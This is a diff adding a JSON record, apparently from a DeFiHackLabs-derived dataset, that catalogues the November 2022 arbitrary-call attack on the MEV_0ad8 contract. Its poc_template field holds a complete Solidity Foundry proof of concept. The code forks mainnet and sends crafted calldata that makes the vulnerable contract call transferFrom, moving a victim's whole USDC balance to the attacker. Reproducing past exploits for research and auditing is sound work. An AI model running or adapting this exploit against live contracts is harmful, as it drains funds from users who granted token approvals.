@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221108_mev_0ad8",
+  "slug": "mev0ad8_arbitrarycall",
+  "vuln_type": "Arbitrary call",
+  "protocol_name": "MEV_0ad8",
+  "attack_date": "2022-11-08",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MEV_0ad8 - Arbitrary call - Lost: $282k - Lost: $282k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\n\n// Attacker: 0xae39a6c2379bef53334ea968f4c711c8cf3898b6\n// Vulnerable Contract: 0x0ad8229d4bc84135786ae752b9a9d53392a8afd4\n// Attack Tx: https://phalcon.blocksec.com/tx/eth/0x674f74b30a3d7bdf15fa60a7c29d96a402ea894a055f624164a8009df98386a0\n//            https://etherscan.io/tx/0x674f74b30a3d7bdf15fa60a7c29d96a402ea894a055f624164a8009df98386a0\n\n// @Analysis\n// https://twitter.com/Supremacy_CA/status/1590337718755954690\n\ncontract Exploit is Test {\n    WETH9 private constant WETH = WETH9(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 private constant USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n\n    address private constant vulnerableContract = 0x0AD8229D4bC84135786AE752B9A9D53392A8afd4;\n    address private constant attacker = 0xAE39A6c2379BEF53334EA968F4c711c8CF3898b6;\n    address private constant victim = 0x211B6a1137BF539B2750e02b9E525CF5757A35aE;\n\n    function testHack() external {\n        vm.createSelectFork(\"mainnet\", 15_926_096);\n\n        // use these tools to decode raw calldata: https://www.ethcmd.com/tools/decode-calldata/  +  https://calldata-decoder.apoorv.xyz/\n        bytes memory payload = abi.encodeWithSelector(\n            0x090f88ca,\n            address(USDC),\n            address(WETH),\n            0, // ?\n            1, // ?\n            abi.encodeWithSelector(IERC20.transferFrom.selector, victim, attacker, USDC.balanceOf(victim))\n        );\n\n        vulnerableContract.call(payload);\n\n        console.log(\"Attacker's profit: %s USDC\", USDC.balanceOf(attacker) / 1e6);\n    }\n}\n\n/* -------------------- Interface -------------------- */\ninterface IERC20 {\n    function transfer(address to, uint256 amount) external returns (bool);\n    function approve(address spender, uint256 amount) external returns (bool);\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n    function transferFrom(address sender, address recipient, uint256 amount) external returns (bool);\n\n    function deliver(\n        uint256 tAmount\n    ) external;\n}\n\ninterface WETH9 {\n    function deposit() external payable;\n    function transfer(address to, uint256 value) external returns (bool);\n    function approve(address guy, uint256 wad) external returns (bool);\n    function withdraw(\n        uint256 wad\n    ) external;\n    function balanceOf(\n        address\n    ) external view returns (uint256);\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-11/MEV_0ad8_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$282k"
+  }
+}
